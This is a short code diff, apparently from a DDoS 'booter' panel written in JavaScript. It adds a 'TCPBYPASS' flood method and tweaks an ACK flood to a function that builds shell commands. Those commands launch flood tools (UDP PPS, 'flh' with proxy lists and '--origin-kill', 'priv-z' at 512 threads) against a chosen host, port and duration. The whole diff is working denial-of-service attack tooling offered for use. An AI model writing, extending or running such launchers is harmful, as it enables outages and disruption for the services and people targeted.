@@ -24,6 +24,7 @@ const methods = {
   FLH: 'flh',
   FLOODX: 'floodx.js',
   ACK: 'ack',
+  TCPBYPASS: 'tcp',
 };
 
 // pid -> { child, method, host, startedAt }
@@ -45,7 +46,8 @@ function generateCommand(method, host, time, port) {
     case 'UDPPPS':    return `./new ${host} ${port} ${time} 32 --pps`;
     case 'FLH':       return `./flh ${host} ${time} 32 4 proxy.txt --origin-kill`;
     case 'PRIVZ':     return `./priv-z -target ${host} -time ${time} -rate 10000 -threads 512`;
-    case 'ACK':       return `./ack ${host} ${port} ${time} 6`;
+    case 'ACK':       return `./ack ${host} ${port} ${time} 4`;
+    case 'TCPBYPASS': return `./tcp ${host} ${port} ${time} 32`;
     default:          return null;
   }
 }
